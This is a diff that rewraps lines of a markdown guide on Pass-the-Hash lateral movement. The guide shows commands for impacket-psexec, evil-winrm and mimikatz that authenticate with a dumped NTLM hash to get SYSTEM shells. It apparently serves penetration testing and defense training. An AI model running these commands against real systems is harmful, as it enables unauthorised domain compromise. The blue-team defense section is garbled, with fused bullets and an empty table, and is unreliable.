@@ -26,8 +26,11 @@ license: Apache-2.0
 
 ## When to Use
 
-- When you have successfully dumped credentials (e.g., from SAM, LSASS, or NTDS.dit) and acquired the NTLM hash of a target user, but the hash resists cracking efforts.
-- To perform lateral movement to other machines where the compromised user has administrative access.
+- When you have successfully dumped credentials (e.g., from SAM, LSASS, or
+  NTDS.dit) and acquired the NTLM hash of a target user, but the hash resists
+  cracking efforts.
+- To perform lateral movement to other machines where the compromised user has
+  administrative access.
 
 ## Prerequisites
 
@@ -42,11 +45,13 @@ license: Apache-2.0
 
 Hashes are typically formatted as `LM_HASH:NTLM_HASH`.
 Example: `aad3b435b51404eeaad3b435b51404ee:88e4d9fabaecf3dec18dd80905521b29`
-*(Note: Active Directory no longer stores the LM hash by default, so it's usually the blank `aad3...04ee` value, but the NTLM portion is what matters).*
+*(Note: Active Directory no longer stores the LM hash by default, so it's
+usually the blank `aad3...04ee` value, but the NTLM portion is what matters).*
 
 ### Phase 2: Execution via Impacket (Linux/Mac)
 
-Impacket provides multiple tools that support the `-hashes` flag to interact with Windows protocols (SMB, WMI, RPC) via PtH.
+Impacket provides multiple tools that support the `-hashes` flag to interact
+with Windows protocols (SMB, WMI, RPC) via PtH.
 
 ```bash
 # Concept: Gain an interactive SYSTEM shell over SMB impacket-psexec Administrator@192.168.1.50 -hashes aad3b435b51404eeaad3b435b51404ee:88e4d9fabaecf3dec18dd80905521b29
@@ -56,7 +61,8 @@ Impacket provides multiple tools that support the `-hashes` flag to interact wit
 
 ### Phase 3: Execution via Evil-WinRM
 
-If WinRM (Port 5985) is enabled on the target, Evil-WinRM provides a highly stable PowerShell session.
+If WinRM (Port 5985) is enabled on the target, Evil-WinRM provides a highly
+stable PowerShell session.
 
 ```bash
 # evil-winrm -i 192.168.1.50 -u Administrator -H 88e4d9fabaecf3dec18dd80905521b29
@@ -64,13 +70,15 @@ If WinRM (Port 5985) is enabled on the target, Evil-WinRM provides a highly stab
 
 ### Phase 4: Execution via Mimikatz (Windows)
 
-If you are operating directly from a compromised Windows machine, you can inject the hash into memory to spawn a process under the context of the target user.
+If you are operating directly from a compromised Windows machine, you can inject
+the hash into memory to spawn a process under the context of the target user.
 
 ```cmd
 # mimikatz.exe "privilege::debug" "sekurlsa::pth /user:Administrator /domain:target.local /ntlm:88e4d9fabaecf3dec18dd80905521b29 /run:cmd.exe" "exit"
 ```
 
-*A new command prompt will open running as the user, allowing access to network shares and execution across the domain.*
+*A new command prompt will open running as the user, allowing access to network
+shares and execution across the domain.*
 
 #### Decision Point 🔀
 
@@ -85,7 +93,8 @@ flowchart TD
 
 ## 🔵 Blue Team Detection & Defense
 
-- **LAPS (Local Administrator Password Solution)**: **Disable NTLM Authentication**: **Windows Defender Credential Guard**: Key Concepts
+- **LAPS (Local Administrator Password Solution)**: **Disable NTLM
+  Authentication**: **Windows Defender Credential Guard**: Key Concepts
 | Concept | Description |
 |---------|-------------|
 
@@ -133,4 +142,5 @@ Recommendations:
 ## References
 
 - Mitre ATT&CK: [Pass the Hash](https://attack.mitre.org/techniques/T1550/002/)
-- HackTricks: [Pass the Hash](https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/pass-the-hash)
+- HackTricks: [Pass the
+  Hash](https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/pass-the-hash)
